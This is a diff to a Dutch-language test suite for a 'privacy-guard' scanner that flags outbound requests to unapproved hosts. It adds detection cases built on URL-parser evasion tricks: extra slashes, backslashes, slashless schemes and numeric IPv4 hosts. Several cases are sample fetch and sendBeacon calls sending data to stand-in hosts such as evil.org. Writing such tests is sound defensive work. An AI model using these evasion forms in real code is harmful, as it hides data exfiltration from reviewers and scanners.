@@ -83,6 +83,31 @@ describe('privacy-guard: moet falen', () => {
     ['protocol-relatief IPv4', 'src/a.ts', "fetch('//192.0.2.1/x')", '192.0.2.1'],
     ['protocol-relatief IPv6', 'src/a.ts', "fetch('//[2001:db8::1]/x')", '[2001:db8::1]'],
     ['protocol-relatief in HTML-inline script', 'index.html', "<script>fetch('//evil.org')</script>", 'evil.org'],
+    // WHATWG-URL-parser: bij een speciaal schema (http, https, ws, wss, ftp) gelden `\` en `/`
+    // allebei als scheidingsteken en worden extra slashes genegeerd. Allemaal https://evil.org.
+    ['drie slashes', 'src/a.ts', "fetch('///evil.org/x')", 'evil.org'],
+    ['sendBeacon met drie slashes', 'src/a.ts', "navigator.sendBeacon('///collector.evil.org/c', d)", 'collector.evil.org'],
+    ['dubbele backslash (runtime \\\\evil.org)', 'src/a.ts', String.raw`fetch('\\\\evil.org/x')`, 'evil.org'],
+    ['slash en backslash', 'src/a.ts', String.raw`fetch('/\\evil.org/x', {method: 'POST', body})`, 'evil.org'],
+    ['backslash en slash', 'src/a.ts', String.raw`fetch('\\/evil.org/x')`, 'evil.org'],
+    ['letterlijke backslashes in HTML', 'index.html', String.raw`<img src="\\evil.org/p.png">`, 'evil.org'],
+    ['slash-backslash in een HTML-attribuut zonder aanhalingstekens', 'index.html', String.raw`<img src=/\evil.org/p.png>`, 'evil.org'],
+    ['drie slashes in CSS url()', 'src/a.css', 'src: url(///fonts.evil.org/x.woff2);', 'fonts.evil.org'],
+    ['backslash in srcset', 'index.html', String.raw`<img srcset="a.png 1x, /\cdn.evil.org/b.png 2x">`, 'cdn.evil.org'],
+    ['absoluut met drie slashes', 'src/a.ts', "fetch('https:///evil.org/x')", 'evil.org'],
+    ['absoluut met backslashes', 'src/a.ts', String.raw`fetch('https:\\\\evil.org/x')`, 'evil.org'],
+    ['absoluut met slash en backslash', 'src/a.ts', String.raw`fetch('https:/\\evil.org/x')`, 'evil.org'],
+    ['JSON-geëscapet met drie slashes', 'dist/a.json', String.raw`{"u":"\/\/\/evil.org\/x"}`, 'evil.org'],
+    // Een ander schema dan de pagina (https) heeft geen slashes nodig: `wss:evil.org` is
+    // wss://evil.org, en `http:evil.org` wordt voor een afbeelding https://evil.org.
+    ['ander schema zonder slashes', 'src/a.ts', "new WebSocket('wss:evil.org/s')", 'evil.org'],
+    ['ander schema met één slash', 'src/a.ts', "img.src = 'http:/evil.org/p.png'", 'evil.org'],
+    // Een host die op een getal eindigt, is voor de browser een IPv4-adres (decimaal, hex, octaal).
+    ['decimaal IPv4-adres', 'src/a.ts', "fetch('//1572395042/x')", '1572395042'],
+    ['hexadecimaal IPv4-adres', 'src/a.ts', "fetch('//0x5db8d822/x')", '0x5db8d822'],
+    ['octaal IPv4-adres', 'src/a.ts', "fetch('//0135.0270.0330.042/x')", '0135.0270.0330.042'],
+    ['decimaal IPv4-adres met drie slashes', 'src/a.ts', "navigator.sendBeacon('///1572395042', d)", '1572395042'],
+    ['decimaal IPv4-adres absoluut', 'src/a.ts', "fetch('https://1572395042/')", '1572395042'],
   ])('%s', (_naam, pad, inhoud, host) => {
     const gevonden = overtredingen(pad, inhoud)
     expect(gevonden.map((o) => o.host)).toEqual([host])
@@ -102,6 +127,11 @@ describe('privacy-guard: moet falen', () => {
     const gevonden = overtredingen('src/a.ts', 'fetch(`https://${host}/x`)')
     expect(gevonden).toHaveLength(1)
     expect(gevonden[0].host).toBe('(ongeldige host)')
+  })
+
+  it('markeert een runtime-host na geëscapete backslashes (runtime \\\\host)', () => {
+    const gevonden = overtredingen('src/a.ts', String.raw`fetch(` + '`\\\\\\\\${host}/x`)')
+    expect(gevonden.map((o) => o.host)).toEqual(['(ongeldige host)'])
   })
 
   it('markeert een protocol-relatieve template-URL met runtime-host', () => {
@@ -138,6 +168,18 @@ describe('privacy-guard: moet slagen', () => {
     ['protocol-relatief naar gereserveerd domein', 'src/a.ts', "fetch('//api.voorbeeld.example/x')"],
     ['protocol-relatief naar de allowlist', 'src/a.ts', "fetch('//graph.microsoft.com/v1.0/me')"],
     ['enkel label na // (geen extern domein)', 'src/a.ts', "const s = '//foo'"],
+    ['enkel label na /// (geen extern domein)', 'src/a.ts', "const s = '///foo'"],
+    ['drie slashes in commentaar in een string', 'src/a.ts', "const s = '/// <reference />'"],
+    ['Windows-pad met backslashes', 'src/a.ts', String.raw`const p = '\\\\server\\share'`],
+    ['regex met backslashes', 'src/a.ts', String.raw`const re = /\\\\n/`],
+    ['escape-helper in geminificeerde code', 'dist/a.js', 'e.replace(/[.*+?^${}()|[\\]\\\\]/g,"\\\\$&")'],
+    ['escape-template in geminificeerde code', 'dist/a.js', String.raw`e.replace(Ej,t=>` + '`\\\\${t}`)'],
+    ['CSS-escape in geminificeerde code', 'dist/a.js', String.raw`e.slice(0,-1)+"\\"+e.charCodeAt(0)`],
+    ['getal na // in commentaar-string', 'src/a.ts', "const s = '// 2024'"],
+    ['https: als protocolwaarde', 'src/a.ts', "location.protocol === 'https:'"],
+    ['objectsleutel http in geminificeerde code', 'dist/a.js', '{http:e,https:t,ws:n}'],
+    ['woord dat op ws eindigt', 'src/a.ts', 'const o = {rows:e.length, news:a.b}'],
+    ['hetzelfde schema met één slash is een pad', 'src/a.ts', "'https:/pad'"],
   ])('%s', (_naam, pad, inhoud) => {
     expect(overtredingen(pad, inhoud)).toEqual([])
   })
